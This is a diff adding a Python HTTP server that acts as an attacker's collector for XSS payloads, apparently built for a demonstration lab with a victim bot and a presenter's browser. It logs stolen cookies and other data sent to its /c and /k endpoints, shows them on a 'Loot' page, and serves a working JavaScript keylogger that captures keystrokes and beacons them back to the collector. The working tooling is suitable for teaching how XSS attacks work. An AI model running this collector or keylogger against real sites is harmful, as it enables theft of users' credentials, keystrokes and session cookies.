@@ -1,0 +1,201 @@
+"""The attacker's collector: where XSS payloads send what they steal.
+
+Listens on COLLECTOR_BIND:8000 only (the attacker's fixed address on `nordvik`, 10.68.0.20). The
+gateway publishes it on 127.0.0.1:8091 for payloads running in the presenter's browser; the victim
+bot and the targets reach it directly on `nordvik`.
+
+  GET /c, GET /k     log the request line (path and query), 204
+  POST /c, POST /k   log the body as well (sendBeacon sends text/plain), 204
+  GET /k.js          the keylogger, as text/javascript (logged too)
+  GET /log.txt       the last 200 log lines, as text/plain
+  GET /              "Loot": the last 30 lines, HTML-escaped, refreshed every 3 s, no scripts
+  anything else      404
+
+Everything logged is attacker-controlled, so it is treated as text: the path is percent-decoded
+(a stolen cookie reads as it was sent), control characters become "·" (no forged log lines), the
+body is capped, and the loot page escapes every value and forbids scripts with its CSP. The log
+is /home/kali/collector.log (tmpfs), opened in append mode for each write so `: > ~/collector.log`
+empties it; it is trimmed to its last lines when it passes MAX_LOG_BYTES, so memory stays bounded.
+"""
+
+import html
+import ipaddress
+import os
+import re
+import sys
+import threading
+from collections import deque
+from datetime import datetime, timezone
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from urllib.parse import unquote
+
+PORT = 8000
+LOG = "/home/kali/collector.log"
+MAX_BODY = 16 * 1024
+MAX_VALUE = 2000
+MAX_LOG_BYTES = 1024 * 1024
+LOG_LINES = 200
+LOOT_LINES = 30
+# C0 controls (tab and newlines included), DEL and C1 controls, plus the Unicode line separators.
+CONTROL = re.compile(r"[\x00-\x1f\x7f-\x9f  ]")
+
+KEYLOGGER = """(() => {
+  const origin = new URL(document.currentScript.src).origin;
+  let b = "", sent = "";
+  addEventListener("keydown", (e) => {
+    if ([...e.key].length === 1 && !e.ctrlKey && !e.metaKey) b += e.key;
+    else if (e.key === "Tab" || e.key === "Enter") b += " ";
+    else if (e.key === "Backspace") b = b.slice(0, -1);
+  }, true);
+  const send = () => {
+    const keys = b.trim();
+    if (!keys || keys === sent) return;
+    sent = keys;
+    navigator.sendBeacon(origin + "/k", location.pathname + " " + keys);
+  };
+  addEventListener("submit", send, true);
+  setInterval(send, 2000);
+})();
+""".encode()
+
+LOOT = """<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta http-equiv="refresh" content="3">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Loot</title>
+<style>
+body {{ margin: 0; padding: 16px; background: #1c1b19; color: #e9e4d8; font: 14px/1.5 ui-monospace, Menlo, Consolas, monospace; }}
+h1 {{ margin: 0 0 8px; font-size: 16px; }}
+pre {{ margin: 0; white-space: pre-wrap; overflow-wrap: anywhere; }}
+p {{ color: #b0a993; }}
+</style>
+</head>
+<body>
+<h1>Loot</h1>
+{body}
+</body>
+</html>
+"""
+
+lock = threading.Lock()
+
+
+def clean(value):
+    """One line of text: control characters become "·", capped at MAX_VALUE characters."""
+    return CONTROL.sub("·", value)[:MAX_VALUE]
+
+
+def tail(count):
+    """The last `count` lines of the log (the file is capped, so this reads at most MAX_LOG_BYTES)."""
+    try:
+        with open(LOG, encoding="utf-8", errors="replace") as f:
+            return [line.rstrip("\n") for line in deque(f, maxlen=count)]
+    except FileNotFoundError:
+        return []
+
+
+def append(line):
+    with lock:
+        with open(LOG, "a", encoding="utf-8") as f:
+            f.write(line + "\n")
+            size = f.tell()
+        if size > MAX_LOG_BYTES:
+            keep = tail(LOG_LINES)
+            with open(LOG, "w", encoding="utf-8") as f:
+                f.write("".join(line + "\n" for line in keep))
+
+
+class Handler(BaseHTTPRequestHandler):
+    server_version = "collector"
+    sys_version = ""
+    # A stalled client can't hold a thread for long.
+    timeout = 10
+
+    def reply(self, status, body=b"", content_type=None, csp=None):
+        self.send_response(status)
+        if content_type:
+            self.send_header("Content-Type", content_type)
+        if csp:
+            self.send_header("Content-Security-Policy", csp)
+        self.send_header("X-Content-Type-Options", "nosniff")
+        self.send_header("Cache-Control", "no-store")
+        if status != 204:  # a 204 carries no Content-Length
+            self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        if self.command != "HEAD":
+            self.wfile.write(body)
+
+    def route(self):
+        return self.path.split("?", 1)[0]
+
+    def record(self, body=""):
+        stamp = datetime.now(timezone.utc).strftime("%Y-%m-%dT%H:%M:%SZ")
+        line = "%s %s %s" % (stamp, self.command, clean(unquote(self.path, errors="replace")))
+        body = clean(body.strip())
+        append(line + (" " + body if body else ""))
+
+    def do_GET(self):
+        route = self.route()
+        if route in ("/c", "/k"):
+            self.record()
+            return self.reply(204)
+        if route == "/k.js":
+            self.record()
+            return self.reply(200, KEYLOGGER, "text/javascript; charset=utf-8")
+        if route == "/log.txt":
+            text = "".join(line + "\n" for line in tail(LOG_LINES))
+            return self.reply(200, text.encode(), "text/plain; charset=utf-8")
+        if route == "/":
+            lines = tail(LOOT_LINES)
+            if lines:
+                body = "<pre>%s</pre>" % html.escape("\n".join(lines))
+            else:
+                body = "<p>Nothing collected yet. Requests to /c and /k show up here.</p>"
+            page = LOOT.format(body=body).encode()
+            return self.reply(200, page, "text/html; charset=utf-8", "default-src 'none'; style-src 'unsafe-inline'")
+        self.reply(404)
+
+    def do_POST(self):
+        if self.route() not in ("/c", "/k"):
+            return self.reply(404)
+        try:
+            length = int(self.headers.get("Content-Length") or 0)
+        except ValueError:
+            return self.reply(400)
+        if length < 0:
+            return self.reply(400)
+        if length > MAX_BODY:
+            self.close_connection = True
+            return self.reply(413)
+        body = self.rfile.read(length).decode("utf-8", errors="replace")
+        self.record(body)
+        self.reply(204)
+
+    def do_other(self):
+        self.reply(404)
+
+    do_HEAD = do_PUT = do_DELETE = do_PATCH = do_OPTIONS = do_other
+
+    def log_message(self, fmt, *args):
+        # The access log stays off: what was collected is in the collector's own log.
+        pass
+
+    def log_error(self, fmt, *args):
+        sys.stderr.write("collector: %s\n" % (fmt % args))
+
+
+def main():
+    bind = os.environ.get("COLLECTOR_BIND", "")
+    try:
+        address = ipaddress.IPv4Address(bind)
+    except ValueError:
+        sys.exit("collector: COLLECTOR_BIND must be a specific IPv4 address")
+    if address.is_unspecified:
+        sys.exit("collector: COLLECTOR_BIND must be a specific IPv4 address")
+    ThreadingHTTPServer((bind, PORT), Handler).serve_forever()
+
+
+if __name__ == "__main__":
+    main()
